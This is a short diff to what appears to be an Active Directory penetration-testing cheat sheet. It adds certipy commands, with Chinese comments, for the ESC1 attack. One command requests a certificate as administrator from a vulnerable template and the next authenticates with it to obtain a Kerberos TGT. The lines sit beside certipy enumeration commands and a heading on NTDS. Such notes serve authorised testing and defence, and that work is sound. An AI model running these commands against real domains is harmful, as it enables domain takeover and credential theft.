@@ -2134,6 +2134,11 @@ certipy-ad find -u "$USER@$DOMAIN" -p "$PASS" -dc-ip $IP
 certipy-ad find -u "$USER@$DOMAIN" -p "$PASS" -dc-ip $IP -vulnerable
 certipy-ad find -u "$USER@$DOMAIN" -p "$PASS" -dc-ip $IP -vulnerable -stdout
 
+# 请求证书 
+certipy-ad req -u "$USER" -p "$PASS" -ca DOM-CA -template VulnESC1  -upn administrator@$DOMAIN -dc-ip "$IP" 
+# 证书认证拿 TGT 
+certipy auth -pfx admin.pfx -dc-ip "$DC_IP"
+
 
 ### 27. DOMAIN CONTROLLER / NTDS!
 
